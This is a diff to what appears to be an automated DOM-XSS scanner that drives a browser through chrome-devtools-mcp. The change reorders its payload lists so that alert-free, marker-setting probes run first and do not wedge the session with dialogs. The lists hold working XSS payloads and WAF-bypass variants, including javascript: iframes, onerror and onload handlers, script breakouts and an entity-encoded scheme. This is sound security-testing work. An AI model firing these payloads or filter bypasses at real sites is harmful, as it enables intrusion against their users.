@@ -97,20 +97,31 @@ def _exec_payloads(gname: str, token: str) -> list[dict]:
     # lands on the invisible child frame and the top-frame read-back never sees it.
     inst_top = f"top['{g}']='{token}'"
     return [
-        # canonical SPA innerHTML DOM-XSS — bare, uncontaminated (detector match)
-        {"label": "iframe-js", "payload": f'<iframe src="javascript:{_ALERT}">'},
-        # INSTRUMENTED twin of the canonical vector: the Angular/trustAsHtml
-        # innerHTML sink (Juice Shop DOM-XSS search) reliably executes the iframe
-        # `javascript:` URI, but the bare form confirms ONLY via the fragile
-        # dialog_fired channel. This twin runs the robust global-set side-effect
-        # INSIDE the javascript: URI — writing `top[...]` (a `javascript:` URI runs
+        # LEAD with the ALERT-FREE instrumented confirmers. They write the robust
+        # global-set side-effect WITHOUT opening a dialog, so on a sink that executes
+        # they confirm on the FIRST probe and never fire an alert — which matters
+        # beyond FP-safety: a `javascript:`/`alert()` payload opens a JS dialog that
+        # chrome-devtools-mcp only auto-dismisses when it appears in a tool RESPONSE;
+        # a dialog that instead blocks the NEXT tool call from returning is never seen
+        # and wedges the session, so every follow-up navigate/evaluate times out — the
+        # 2026-11-29 DOM-oracle slow-grind (24 dom-sinks x the battery, all timing
+        # out). Trying the non-dialog vectors first sidesteps that for the common
+        # case; the alert/detector vectors (kept below for the dialog_fired channel,
+        # detector/victim substring-match, and a real-world PoC) follow.
+        #
+        # iframe-js-global: instrumented twin of the canonical Angular/trustAsHtml
+        # innerHTML DOM-XSS vector (the Juice Shop search sink reliably executes the
+        # iframe `javascript:` URI). It writes `top[...]` — a `javascript:` URI runs
         # in the CHILD frame's window, so the write must target the top frame the
-        # read-back reads) and deliberately firing NO alert (an open dialog blocks
-        # Runtime.evaluate and can wedge the read-back). So the vector that actually
-        # EXECUTES on this sink type confirms on the reliable global_set channel,
-        # independent of dialog capture. The bare `iframe-js` above keeps the alert
-        # for detector/victim substring-match + real-world PoC.
+        # read-back reads — and fires no alert.
         {"label": "iframe-js-global", "payload": f'<iframe src="javascript:{inst_top};void 0">'},
+        # pure instrumented global-set marker (no dialog) — for a sink that strips the
+        # iframe but runs an img onerror handler; also the original FP-safe fallback
+        # for targets that suppress dialogs entirely.
+        {"label": "img-onerror-global", "payload": f"\"><img src=x onerror=\"{inst}\">"},
+        # canonical SPA innerHTML DOM-XSS — bare, uncontaminated (detector match +
+        # dialog_fired channel + real-world PoC).
+        {"label": "iframe-js", "payload": f'<iframe src="javascript:{_ALERT}">'},
         # attribute-break then the same canonical iframe
         {"label": "attr-iframe-js", "payload": f'"><iframe src="javascript:{_ALERT}">'},
         # svg onload — instrumented twin (global-set) + alert, runs via innerHTML
@@ -120,9 +131,6 @@ def _exec_payloads(gname: str, token: str) -> list[dict]:
         # reflected / script-context break (server-body HTML sink; Video-XSS style)
         {"label": "script-break", "payload": f'</script><script>{_ALERT}</script>'},
         {"label": "reflected-script", "payload": f'"><script>{_ALERT}</script>'},
-        # pure instrumented global-set fallback (no dialog) — the original FP-safe
-        # marker, for targets that suppress dialogs entirely
-        {"label": "img-onerror-global", "payload": f"\"><img src=x onerror=\"{inst}\">"},
     ]
 
 
@@ -141,6 +149,13 @@ def _exec_payloads_waf(gname: str, token: str) -> list[dict]:
     inst = f"window['{g}']='{token}'"
     inst_top = f"top['{g}']='{token}'"   # iframe js: URI runs in the child frame
     return [
+        # LEAD with the ALERT-FREE instrumented entity-encoded twin: the encoded-scheme
+        # iframe that reaches the canonical Angular/trustAsHtml sink past a literal-
+        # `javascript:` filter, carrying the robust global-set side-effect and firing
+        # NO alert — so it confirms on the first probe without opening a dialog that
+        # would wedge the chrome-devtools-mcp session (see _exec_payloads' note).
+        {"label": "waf-entity-scheme-global",
+         "payload": f'<iframe src="javascript&colon;{inst_top};void 0">'},
         # mixed-case img onerror — instrumented twin + alert
         {"label": "waf-case-img", "payload": f'"><ImG sRc=x OnErRoR="{inst};{_ALERT}">'},
         # svg with a `/` separator instead of a space (no-space WAF bypass) + alert
@@ -149,12 +164,6 @@ def _exec_payloads_waf(gname: str, token: str) -> list[dict]:
         {"label": "waf-slash-iframe", "payload": f'<iframe/src="javascript:{_ALERT}">'},
         # HTML-entity-encoded scheme colon — defeats a literal `javascript:` filter
         {"label": "waf-entity-scheme", "payload": '<iframe src="javascript&colon;alert(`xss`)">'},
-        # INSTRUMENTED entity-encoded twin: the encoded-scheme iframe that reaches
-        # the canonical Angular/trustAsHtml sink past a literal-`javascript:` filter,
-        # carrying the robust global-set side-effect (not only an alert) so it
-        # confirms on the reliable channel when dialogs are suppressed.
-        {"label": "waf-entity-scheme-global",
-         "payload": f'<iframe src="javascript&colon;{inst_top};void 0">'},
         # body/onload page-level breakout (for a full-document reflection sink)
         {"label": "waf-body-onload", "payload": f'"><body onload="{inst};{_ALERT}">'},
     ]
